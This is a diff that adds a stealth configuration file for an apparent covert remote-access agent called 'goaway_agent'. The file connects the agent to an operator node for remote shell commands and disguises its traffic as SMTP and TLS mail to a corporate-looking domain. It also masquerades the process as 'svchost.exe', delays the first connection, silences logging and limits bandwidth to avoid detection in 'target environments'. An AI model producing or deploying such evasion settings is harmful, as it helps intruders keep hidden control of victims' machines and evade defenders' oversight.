@@ -1,0 +1,56 @@
+# Stealth and evasion configuration
+# Usage:
+#   Agent: ./goaway_agent --config config/stealth.yaml
+# Note: Combines process disguise, delayed online, and silent logging
+#       for maximum stealth in target environments
+
+# Active mode target node address
+connect: "192.168.1.100:9999"
+
+# Communication encryption key
+secret: "123"
+
+# Upstream protocol type (SMTP for traffic disguise)
+upstream: "smtp"
+
+# SMTP domain for disguise
+smtp_domain: "mail.corporate.com"
+
+# SMTP send jitter in milliseconds
+smtp_jitter: 200
+
+# Enable TLS encryption
+tls_enable: true
+
+# TLS SNI domain name
+domain: "mail.corporate.com"
+
+# Process name disguise (replaces process name in task manager/ps)
+procname: "svchost.exe"
+
+# Delayed online: random wait 0~N seconds before first connection
+delay: 300
+
+# Shell command timeout in seconds (0 = unlimited)
+shell_timeout: 60
+
+# Graceful shutdown timeout in seconds
+grace_timeout: 3
+
+# Enable heartbeat
+heartbeat: true
+
+# Heartbeat interval in seconds
+heartbeat_interval: 60
+
+# Reconnect interval in seconds
+reconnect: 120
+
+# Log level (silent for maximum stealth)
+log_level: "silent"
+
+# Enable VIP evasion auto-update
+# update: true
+
+# Bandwidth limit to avoid traffic spikes
+bandwidth: "200KB"
